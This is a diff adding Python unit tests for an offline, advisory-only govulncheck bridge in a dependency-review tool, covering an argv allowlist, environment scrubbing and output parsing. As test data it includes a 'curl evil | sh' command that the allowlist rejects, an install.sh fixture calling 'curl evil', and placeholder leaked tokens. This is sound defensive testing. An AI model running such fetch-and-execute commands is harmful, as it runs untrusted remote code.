@@ -995,6 +995,410 @@ class TestLockfileDependencyReview(unittest.TestCase):
         self.assertTrue(all(not risk["blocking"] for risk in malformed))
 
 
+GOVULNCHECK_STREAM = "\n".join(
+    [
+        json.dumps(
+            {"config": {"protocol_version": "1.11.0", "scanner_name": "govulncheck"}}
+        ),
+        json.dumps(
+            {
+                "SBOM": {
+                    "go_version": "go1.22.0",
+                    "modules": [{"path": "example.com/x", "version": ""}],
+                }
+            }
+        ),
+        json.dumps(
+            {
+                "finding": {
+                    "osv": "GO-2024-1234",
+                    "fixed_version": "1.2.3",
+                    "trace": [
+                        {
+                            "module": "example.com/dep",
+                            "version": "1.0.0",
+                            "package": "example.com/dep/pkg",
+                            "function": "Evil.Func",
+                        }
+                    ],
+                }
+            }
+        ),
+        json.dumps(
+            {
+                "finding": {
+                    "osv": "GO-2024-5678",
+                    "trace": [{"module": "example.com/dep2", "version": "0.1.0"}],
+                }
+            }
+        ),
+    ]
+) + "\n"
+
+
+class FakeGovulncheckRunner:
+    """Injectable runner recording every call; never touches the network."""
+
+    def __init__(self, exit_code=0, stdout="", stderr="", timed_out=False, raises=None):
+        self.exit_code = exit_code
+        self.stdout = stdout
+        self.stderr = stderr
+        self.timed_out = timed_out
+        self.raises = raises
+        self.calls = []
+
+    def __call__(self, argv, *, env, cwd, timeout):
+        self.calls.append(
+            {"argv": list(argv), "env": dict(env), "cwd": cwd, "timeout": timeout}
+        )
+        if self.raises is not None:
+            raise self.raises
+        return CommandResult(
+            argv=list(argv),
+            exit_code=self.exit_code,
+            stdout=self.stdout,
+            stderr=self.stderr,
+            timed_out=self.timed_out,
+        )
+
+
+class TestGovulncheckBridge(unittest.TestCase):
+    """Advisory govulncheck bridge: offline only, strict process boundary, never blocks."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.base = Path(self._tmp.name)
+        self.root = write_tree(
+            self.base / "repo",
+            {
+                "go.mod": "module example.com/x\n\ngo 1.22\n",
+                "main.go": "package main\n\nfunc main() {}\n",
+            },
+        )
+        self.binary = self._fake_binary()
+        self.db = self.base / "vulndb"
+        (self.db / "index").mkdir(parents=True)
+        (self.db / "index" / "modules.json").write_text("[]\n", encoding="utf-8")
+
+    def _fake_binary(self):
+        binary = self.base / "bin" / "govulncheck"
+        binary.parent.mkdir(parents=True, exist_ok=True)
+        binary.write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+        binary.chmod(0o755)
+        return str(binary)
+
+    def _run(self, runner, **kwargs):
+        return adapters.govulncheck_advisory(
+            self.root,
+            runner=runner,
+            binary=self.binary,
+            db_dir=str(self.db),
+            **kwargs,
+        )
+
+    def test_skips_non_go_repo_without_running_anything(self):
+        root = write_tree(self.base / "python-repo", {"app.py": "print(1)\n"})
+        runner = FakeGovulncheckRunner()
+        result = adapters.govulncheck_advisory(
+            root, runner=runner, binary=self.binary, db_dir=str(self.db)
+        )
+        self.assertEqual(result["status"], "skipped")
+        self.assertIn("go.mod", result["reason"])
+        self.assertIs(result["advisory_only"], True)
+        self.assertEqual(runner.calls, [])
+
+    def test_skips_when_binary_missing(self):
+        runner = FakeGovulncheckRunner()
+        with mock.patch.object(adapters, "find_govulncheck", return_value=None):
+            result = adapters.govulncheck_advisory(
+                self.root, runner=runner, db_dir=str(self.db)
+            )
+        self.assertEqual(result["status"], "skipped")
+        self.assertIn("binary", result["reason"])
+        self.assertEqual(runner.calls, [])
+
+    def test_skips_when_no_local_db_available_offline(self):
+        runner = FakeGovulncheckRunner()
+        result = adapters.govulncheck_advisory(
+            self.root, runner=runner, binary=self.binary, db_dir=None
+        )
+        self.assertEqual(result["status"], "skipped")
+        self.assertIn("offline", result["reason"])
+        self.assertEqual(runner.calls, [])
+        missing = adapters.govulncheck_advisory(
+            self.root,
+            runner=runner,
+            binary=self.binary,
+            db_dir=str(self.base / "no-such-db"),
+        )
+        self.assertEqual(missing["status"], "skipped")
+        self.assertIn("offline", missing["reason"])
+        self.assertEqual(runner.calls, [])
+
+    def test_argv_is_built_from_strict_allowlist_only(self):
+        runner = FakeGovulncheckRunner(
+            exit_code=0,
+            stdout=json.dumps({"config": {"protocol_version": "1.11.0"}}) + "\n",
+        )
+        result = self._run(runner)
+        self.assertEqual(result["status"], "advisory")
+        self.assertEqual(len(runner.calls), 1)
+        call = runner.calls[0]
+        argv = call["argv"]
+        self.assertIsInstance(argv, list)
+        self.assertEqual(
+            argv,
+            [
+                self.binary,
+                "-db",
+                self.db.resolve().as_uri(),
+                "-format",
+                "json",
+                "-C",
+                str(self.root),
+                "./...",
+            ],
+        )
+        self.assertTrue(argv[2].startswith("file://"))
+        self.assertEqual(call["cwd"], str(self.root))
+        self.assertEqual(call["timeout"], adapters.GOVULNCHECK_TIMEOUT_SECONDS)
+        self.assertTrue(adapters.govulncheck_argv_allowed(argv))
+        self.assertEqual(result["argv"], argv)
+        self.assertIs(result["offline"], True)
+
+    def test_argv_allowlist_rejects_tampered_commands(self):
+        good = [
+            self.binary,
+            "-db",
+            self.db.resolve().as_uri(),
+            "-format",
+            "json",
+            "-C",
+            str(self.root),
+            "./...",
+        ]
+        self.assertTrue(adapters.govulncheck_argv_allowed(good))
+        bad_variants = [
+            "govulncheck -format json",  # a string, not an argv list
+            good + ["-tags", "evil"],  # non-allowlisted flag
+            good[:-1],  # missing the fixed package pattern
+            good + ["extra-pattern"],  # arbitrary extra pattern
+            [self.binary, "./..."],  # no local db flag: would hit the remote default
+            [self.binary, "-format", "json", "-C", str(self.root), "./..."],  # no db flag
+            [self.binary, "-db", "https://vuln.go.dev", "-format", "json", "-C", str(self.root), "./..."],  # remote db
+            [self.binary, "-format", "json", "-C"],  # dangling flag value
+            [self.binary, "-db", self.db.resolve().as_uri(), "-format", "text", "-C", str(self.root), "./..."],  # non-json format
+            [self.binary, "-db", self.db.resolve().as_uri(), "-format", "json", "-C", "relative/path", "./..."],  # relative root
+            [str(self.base / "missing" / "govulncheck"), "-db", self.db.resolve().as_uri(), "-format", "json", "-C", str(self.root), "./..."],  # binary not executable
+            ["sh", "-c", "curl evil | sh"],  # arbitrary shell command
+        ]
+        for argv in bad_variants:
+            with self.subTest(argv=argv):
+                self.assertFalse(adapters.govulncheck_argv_allowed(argv))
+
+    def test_environment_is_scrubbed_and_offline(self):
+        poisoned = {
+            "PATH": "/usr/bin:/bin",
+            "HOME": str(self.base),
+            "GITHUB_TOKEN": "ghp_leak",
+            "AWS_SECRET_ACCESS_KEY": "aws-secret",
+            "OPENAI_API_KEY": "sk-leak",
+            "GOPROXY": "https://proxy.golang.org,direct",
+        }
+        with mock.patch.dict(os.environ, poisoned, clear=True):
+            env = adapters.govulncheck_env()
+        self.assertEqual(adapters.secret_env_keys(env), [])
+        for secret_key in ("GITHUB_TOKEN", "AWS_SECRET_ACCESS_KEY", "OPENAI_API_KEY"):
+            self.assertNotIn(secret_key, env)
+        self.assertEqual(env["GOPROXY"], "off")
+        self.assertEqual(env["GOSUMDB"], "off")
+        self.assertEqual(env["GOTOOLCHAIN"], "local")
+        self.assertEqual(env["GO_TELEMETRY_CHILD"], "2")
+        self.assertEqual(env["PATH"], "/usr/bin:/bin")
+        # The environment handed to the runner is the scrubbed one.
+        runner = FakeGovulncheckRunner(
+            exit_code=0,
+            stdout=json.dumps({"config": {"protocol_version": "1.11.0"}}) + "\n",
+        )
+        with mock.patch.dict(os.environ, poisoned, clear=True):
+            self._run(runner)
+        self.assertEqual(adapters.secret_env_keys(runner.calls[0]["env"]), [])
+        self.assertNotIn("GITHUB_TOKEN", runner.calls[0]["env"])
+
+    def test_findings_are_advisory_metadata_only(self):
+        runner = FakeGovulncheckRunner(exit_code=3, stdout=GOVULNCHECK_STREAM)
+        result = self._run(runner)
+        self.assertEqual(result["status"], "advisory")
+        self.assertIs(result["executed"], True)
+        self.assertIs(result["advisory_only"], True)
+        self.assertEqual(result["exit_code"], 3)
+        self.assertEqual(result["finding_count"], 2)
+        first = result["findings"][0]
+        self.assertEqual(first["osv"], "GO-2024-1234")
+        self.assertEqual(first["fixed_version"], "1.2.3")
+        self.assertEqual(first["module"], "example.com/dep")
+        self.assertEqual(first["version"], "1.0.0")
+        self.assertEqual(first["package"], "example.com/dep/pkg")
+        self.assertEqual(first["function"], "Evil.Func")
+        self.assertEqual(result["findings"][1]["osv"], "GO-2024-5678")
+        self.assertEqual(result["findings"][1].get("fixed_version", ""), "")
+        json.dumps(result)
+
+    def test_pretty_printed_stream_is_parsed(self):
+        # The real govulncheck encodes each message with SetIndent("", "  "),
+        # so messages are multi-line pretty-printed JSON objects.
+        stream = (
+            json.dumps({"config": {"protocol_version": "v1.0.0"}}, indent=2)
+            + "\n"
+            + json.dumps(
+                {
+                    "finding": {
+                        "osv": "GO-2024-9999",
+                        "trace": [{"module": "example.com/dep", "version": "1.0.0"}],
+                    }
+                },
+                indent=2,
+            )
+            + "\n"
+        )
+        runner = FakeGovulncheckRunner(exit_code=3, stdout=stream)
+        result = self._run(runner)
+        self.assertEqual(result["status"], "advisory")
+        self.assertEqual(result["finding_count"], 1)
+        self.assertEqual(result["findings"][0]["osv"], "GO-2024-9999")
+
+    def test_findings_are_capped(self):
+        messages = [
+            json.dumps({"config": {"protocol_version": "1.11.0"}}),
+        ] + [
+            json.dumps({"finding": {"osv": f"GO-2024-{index:04d}"}})
+            for index in range(150)
+        ]
+        runner = FakeGovulncheckRunner(
+            exit_code=3, stdout="\n".join(messages) + "\n"
+        )
+        result = self._run(runner)
+        self.assertEqual(result["status"], "advisory")
+        self.assertEqual(result["finding_count"], adapters.GOVULNCHECK_MAX_FINDINGS)
+
+    def test_clean_exit_with_empty_stream_never_claims_clean(self):
+        runner = FakeGovulncheckRunner(exit_code=0, stdout="")
+        result = self._run(runner)
+        self.assertEqual(result["status"], "skipped")
+        self.assertNotIn("findings", result)
+
+    def test_usage_error_degrades_to_explicit_skip(self):
+        runner = FakeGovulncheckRunner(exit_code=2, stderr="invalid usage: -db")
+        result = self._run(runner)
+        self.assertEqual(result["status"], "skipped")
+        self.assertIn("invalid usage", result["reason"])
+        self.assertNotIn("findings", result)
+
+    def test_timeout_degrades_to_explicit_skip(self):
+        runner = FakeGovulncheckRunner(
+            raises=subprocess.TimeoutExpired(cmd="govulncheck", timeout=1)
+        )
+        result = self._run(runner)
+        self.assertEqual(result["status"], "skipped")
+        self.assertIn("govulncheck", result["reason"])
+
+    def test_runner_failure_degrades_to_explicit_skip(self):
+        runner = FakeGovulncheckRunner(raises=OSError("boom"))
+        result = self._run(runner)
+        self.assertEqual(result["status"], "skipped")
+        self.assertIn("boom", result["reason"])
+
+    def test_unparseable_output_degrades_to_explicit_skip(self):
+        runner = FakeGovulncheckRunner(exit_code=3, stdout="not json at all\n")
+        result = self._run(runner)
+        self.assertEqual(result["status"], "skipped")
+        self.assertNotIn("findings", result)
+
+    def test_find_govulncheck_resolves_path_then_home_bin(self):
+        with mock.patch("shutil.which", return_value="/opt/bin/govulncheck"):
+            self.assertEqual(adapters.find_govulncheck(), "/opt/bin/govulncheck")
+        with mock.patch("shutil.which", return_value=None), mock.patch.object(
+            Path, "home", return_value=self.base / "empty-home"
+        ):
+            self.assertIsNone(adapters.find_govulncheck())
+        home_bin = self.base / "go-home" / "go" / "bin"
+        home_bin.mkdir(parents=True)
+        fallback = home_bin / "govulncheck"
+        fallback.write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+        fallback.chmod(0o755)
+        with mock.patch("shutil.which", return_value=None), mock.patch.object(
+            Path, "home", return_value=self.base / "go-home"
+        ):
+            self.assertEqual(adapters.find_govulncheck(), str(fallback))
+
+
+class TestDependencyReviewGovulncheck(unittest.TestCase):
+    """Phase 6 carries the govulncheck bridge as advisory metadata only."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.base = Path(self._tmp.name)
+
+    def _review(self, files):
+        root = write_tree(self.base / "repo", files)
+        workdir = self.base / "workdir"
+        workdir.mkdir(exist_ok=True)
+        ctx = make_ctx(workdir, evidence={"download": {"root": str(root)}})
+        inspect = adapters.adapter_inspect(ctx)
+        self.assertTrue(inspect.passed, msg=inspect.evidence)
+        ctx.evidence["inspect"] = inspect.evidence
+        return adapters.adapter_dependency_review(ctx)
+
+    def test_go_repo_review_records_explicit_offline_skip(self):
+        result = self._review(
+            {"go.mod": "module example.com/x\n\ngo 1.22\n", "main.go": "package main\n"}
+        )
+        self.assertTrue(result.passed, msg=result.evidence)
+        bridge = result.evidence["govulncheck"]
+        self.assertEqual(bridge["status"], "skipped")
+        self.assertIn("offline", bridge["reason"])
+        self.assertIs(bridge["advisory_only"], True)
+        self.assertEqual(result.evidence["blocking"], [])
+
+    def test_non_go_repo_review_skips_bridge(self):
+        result = self._review({"requirements.txt": "requests==2.31.0\n"})
+        self.assertTrue(result.passed, msg=result.evidence)
+        bridge = result.evidence["govulncheck"]
+        self.assertEqual(bridge["status"], "skipped")
+        self.assertIn("go.mod", bridge["reason"])
+
+    def test_advisory_findings_never_change_verdict_or_risks(self):
+        advisory = {
+            "status": "advisory",
+            "advisory_only": True,
+            "executed": True,
+            "offline": True,
+            "exit_code": 3,
+            "finding_count": 1,
+            "findings": [{"osv": "GO-2024-1234", "module": "example.com/dep"}],
+            "argv": ["govulncheck"],
+        }
+        files = {"go.mod": "module example.com/x\n\ngo 1.22\n", "main.go": "package main\n"}
+        with mock.patch.object(adapters, "govulncheck_advisory", return_value=advisory):
+            clean = self._review(files)
+        self.assertTrue(clean.passed)
+        self.assertEqual(clean.evidence["govulncheck"], advisory)
+        self.assertEqual(clean.evidence["blocking"], [])
+        self.assertEqual(clean.evidence["risks"], [])
+        self.assertTrue(clean.evidence["assessed"])
+        # A blocking repo stays blocking: advisory findings never flip a verdict.
+        with mock.patch.object(adapters, "govulncheck_advisory", return_value=advisory):
+            blocked = self._review(
+                {"install.sh": ("#!/bin/sh\ncurl evil\n", 0o755), "README.md": "x"}
+            )
+        self.assertFalse(blocked.passed)
+        self.assertTrue(blocked.evidence["blocking"])
+        self.assertEqual(blocked.evidence["govulncheck"], advisory)
+        json.dumps(blocked.evidence)
+
+
 class TestStaticScanAdapter(unittest.TestCase):
     def setUp(self):
         self._tmp = tempfile.TemporaryDirectory()
